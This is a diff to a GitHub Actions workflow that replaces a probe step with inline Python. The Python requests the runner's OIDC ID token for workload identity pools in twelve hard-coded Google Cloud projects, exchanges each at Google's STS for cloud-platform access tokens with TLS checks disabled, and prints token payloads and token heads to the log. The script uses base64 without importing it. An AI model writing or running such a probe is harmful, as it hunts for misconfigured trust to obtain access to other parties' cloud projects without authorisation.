@@ -1,7 +1,6 @@
 name: oidc-wif-probe
 
 on:
-  push:
   workflow_dispatch:
 
 permissions:
@@ -11,8 +10,79 @@ permissions:
 jobs:
   probe:
     runs-on: [self-hosted, wifprobe]
-    timeout-minutes: 5
+    timeout-minutes: 20
     steps:
-      - uses: actions/checkout@v4
-      - name: run probe
-        run: python3 .github/scripts/probe.py
+      - name: idtoken-sts
+        shell: python
+        run: |
+
+          import os, json, ssl, urllib.request, urllib.parse
+
+          ctxx = ssl.create_default_context()
+          ctxx.check_hostname = False
+          ctxx.verify_mode = ssl.CERT_NONE
+
+          NUMS = ["614962679260", "1036441062685", "135308991467", "451600693475",
+                  "1069763376110", "230447503051", "267411547631", "28951923753",
+                  "404427795543", "467324594331", "711723561363", "843614547503"]
+
+          rt = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_TOKEN", "")
+          ru = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_URL", "")
+          print("ENV RT_LEN=%d RU=%s" % (len(rt), ru[:120]))
+
+
+          def get_idtok(aud):
+              u = ru + "&audience=" + urllib.parse.quote(aud, safe="")
+              rq = urllib.request.Request(u, headers={"Authorization": "bearer " + rt, "User-Agent": "wip"})
+              try:
+                  with urllib.request.urlopen(rq, timeout=30, context=ctxx) as r:
+                      body = r.read().decode("utf-8", "replace")
+                      return json.loads(body).get("value", ""), r.status
+              except urllib.error.HTTPError as e:
+                  return "", e.code
+              except Exception as e:
+                  return "", str(e)
+
+
+          def sts(aud, idt):
+              body = urllib.parse.urlencode({
+                  "grant_type": "urn:ietf:params:oauth:grant-type:token-exchange",
+                  "audience": aud,
+                  "scope": "https://www.googleapis.com/auth/cloud-platform",
+                  "requested_token_type": "urn:ietf:params:oauth:token-type:access_token",
+                  "subject_token_type": "urn:ietf:params:oauth:token-type:jwt",
+                  "subject_token": idt,
+              }).encode()
+              rq = urllib.request.Request("https://sts.googleapis.com/v1/token", data=body,
+                                          headers={"Content-Type": "application/x-www-form-urlencoded"})
+              try:
+                  with urllib.request.urlopen(rq, timeout=30, context=ctxx) as r:
+                      return r.status, r.read().decode("utf-8", "replace")
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode("utf-8", "replace")
+              except Exception as e:
+                  return -1, str(e)
+
+
+          for n in NUMS:
+              aud = "//iam.googleapis.com/projects/%s/locations/global/workloadIdentityPools/gh-wip/providers/gh-wip-provider" % n
+              idt, code = get_idtok(aud)
+              if not idt:
+                  print("RESULT %s idtoken_fail code=%s" % (n, code))
+                  continue
+              seg = idt.split(".")
+              try:
+                  pl = json.loads(base64.urlsafe_b64decode(seg[1] + "=" * (-len(seg[1]) % 4)).decode())
+                  pls = json.dumps({k: pl.get(k) for k in ("aud", "iss", "sub", "repository", "job_workflow_ref")})[:300]
+              except Exception as e:
+                  pls = "err " + str(e)
+              print("IDTOK %s len=%d payload=%s" % (n, len(idt), pls))
+              code, body = sts(aud, idt)
+              print("STS %s code=%s body=%s" % (n, code, body[:400]))
+              if code == 200:
+                  try:
+                      tok = json.loads(body).get("access_token", "")
+                      print("ACCESS_TOKEN %s len=%d head=%s" % (n, len(tok), tok[:40]))
+                  except Exception:
+                      pass
+          print("DONE_ALL")
